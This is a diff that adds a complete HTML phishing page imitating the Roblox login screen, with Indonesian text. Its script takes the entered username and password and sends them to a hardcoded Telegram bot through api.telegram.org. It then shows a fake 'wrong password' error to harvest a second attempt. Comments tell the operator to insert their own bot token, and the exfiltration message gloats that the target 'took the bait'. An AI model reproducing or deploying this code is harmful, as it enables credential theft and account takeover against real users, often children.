@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox</title>
+    <style>
+        body { background-color: #393b3d; font-family: 'HCo Gotham SSm', Helvetica, Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { background: white; padding: 40px; border-radius: 8px; width: 350px; text-align: center; box-shadow: 0 4px 8px rgba(0,0,0,0.2); }
+        h1 { color: #454749; font-size: 24px; margin-bottom: 20px; }
+        input { width: 90%; padding: 12px; margin: 10px 0; border: 1px solid #c3c3c3; border-radius: 4px; background: #f2f2f2; }
+        #btn-login { width: 100%; padding: 12px; background: #0084ff; color: white; border: none; border-radius: 4px; font-weight: bold; cursor: pointer; margin-top: 10px; }
+        #error-msg { color: #f44336; font-size: 13px; margin-top: 10px; display: none; }
+        .logo { width: 50px; margin-bottom: 10px; }
+    </style>
+</head>
+<body>
+
+    <div class="login-box">
+        <img src="https://images.rbxcdn.com/7483033bfc91cca939589d697f28246f.png" class="logo">
+        <h1>Login ke Roblox</h1>
+        <input type="text" id="user" placeholder="Username/Email/Phone">
+        <input type="password" id="pass" placeholder="Password">
+        <div id="error-msg">Username atau password salah! Silakan coba lagi.</div>
+        <button id="btn-login" onclick="sendData()">Log In</button>
+    </div>
+
+    <script>
+        const TOKEN = "8724538119:AAE8QSVhgAP2A0xORQ8pZ_NgwMuNr6HdC48"; // Taruh Token Bot Tele Lu di sini
+        const CHAT_ID = "8263411558"; // Taruh Chat ID Tele Lu di sini
+
+        function sendData() {
+            let u = document.getElementById('user').value;
+            let p = document.getElementById('pass').value;
+            let err = document.getElementById('error-msg');
+
+            if(u == "" || p == "") {
+                alert("Harap isi semua kolom!");
+                return;
+            }
+
+            // Pesan yang dikirim ke Bot Tele
+            let pesan = `🔔 [ VAXZN-ROBLOX LOG ] 🔔\n\n👤 User: ${u}\n🔑 Pass: ${p}\n\nTarget kena pancing, Sepuh! 🗿🤘`;
+
+            // Kirim ke Telegram API
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}`)
+            .then(res => {
+                // Setelah kirim, tampilkan error palsu
+                err.style.display = "block";
+                document.getElementById('pass').value = ""; // Kosongin password biar dia ngisi lagi
+            })
+            .catch(err => {
+                console.log("Koneksi gagal!");
+            });
+        }
+    </script>
+</body>
+</html>
